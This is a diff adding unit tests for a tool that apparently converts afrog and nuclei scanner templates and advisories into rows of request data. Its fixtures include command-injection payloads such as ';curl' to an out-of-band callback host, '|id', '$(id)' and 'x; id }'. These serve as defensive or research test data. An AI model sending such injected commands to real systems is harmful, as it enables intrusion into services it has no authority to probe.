@@ -41,6 +41,17 @@ http:
     payloads: {payload: ["%60id%60", "|id"]}
 """
 
+AFROG = """
+id: x
+info: {name: X command injection, description: a flaw}
+set: {oobHTTP: oob.HTTP, r: "randomInt(1, 9)", s: '"a" + randomLowercase(3)'}
+rules:
+  r0:
+    request: {method: POST, path: /ping, headers: {X-Id: "{{s}}"}, body: "host=;curl {{oobHTTP}}"}
+  r1:
+    request: {method: GET, path: "/a%3Bid?q={{r}}"}
+"""
+
 
 class Files(unittest.TestCase):
     def rows(self, files: list[tuple[str, str, str]], which: str) -> list[dict]:
@@ -87,6 +98,41 @@ class Files(unittest.TestCase):
             "request_2": {"path": "/a", "x": "`id`"}, "request_3": {"path": "/a", "x": "|id"}})
         (call,) = [calls.call("a", row["text"], True, "")]
         self.assertEqual(json.loads(call["body"])["params"]["arguments"]["request_1"]["go"], "1")
+
+    @unittest.skipUnless(yaml, "needs PyYAML")
+    def test_an_afrog_template_is_one_row_of_its_part(self):
+        text = AFROG
+        which = pinned.part("poc-afrog", "p/x.yaml")
+        self.assertEqual(self.rows([("poc-afrog", "p/x.yaml", text)], "dev" if which == "held" else "held"), [])
+        rows = self.rows([("poc-afrog", "p/x.yaml", text), ("poc-afrog", "p/x.yaml", text)], which)
+        self.assertEqual([json.loads(r["text"]) for r in rows], [{
+            "request_1": {"path": "/ping", "X-Id": f"a{pinned.FILLER}", "host": f";curl http://{pinned.CALLBACK}"},
+            "request_2": {"path": "/a;id", "q": "517"}}])
+        self.assertFalse(pinned.OTHER.search(pinned.about(text)))
+        self.assertTrue(pinned.OTHER.search(pinned.about(text.replace("a flaw", "a deserialization flaw"))))
+
+    def test_the_parts_are_a_third_and_two_thirds(self):
+        parts_of = [pinned.part("poc-nuclei", f"http/{i}.yaml") for i in range(3000)]
+        self.assertTrue(900 < parts_of.count("dev") < 1100)
+        self.assertEqual(pinned.part("log", "a"), "")
+
+    @unittest.skipUnless(yaml, "needs PyYAML")
+    def test_the_calls_of_an_advisory(self):
+        details = """x
+```json
+{"method": "tools/call", "params": {"name": "a", "arguments": {"path": "x; id }", "n": 1}}}
+```
+```js
+client.callTool({name: 'b', arguments: {branch: "$(id)"}}); let arguments: {
+```
+"""
+        rows = self.rows([("advisory", "a.json", json.dumps({"details": details}))], "all")
+        self.assertEqual([json.loads(r["text"]) for r in rows], [{"path": "x; id }", "n": 1}, {"branch": "$(id)"}])
+
+    def test_values_of_a_whole_list(self):
+        rows = self.rows([("agent-regex", "r.yaml", "  - regex: '(a|b);'\n"), ("parser-regex", "p.conf", "    Regex  ^(?<a>x)$ \n"),
+                          ("test-url", "u.py", "        'url': 'https://e.example/?a=1&b=2',\n        'url': 'https://e.example/x',\n")], "all")
+        self.assertEqual([r["text"] for r in rows], ["(a|b);", "^(?<a>x)$", "https://e.example/?a=1&b=2"])
 
     @unittest.skipUnless(yaml, "needs PyYAML")
     def test_parts_go_by_the_file_and_a_template_is_filled(self):
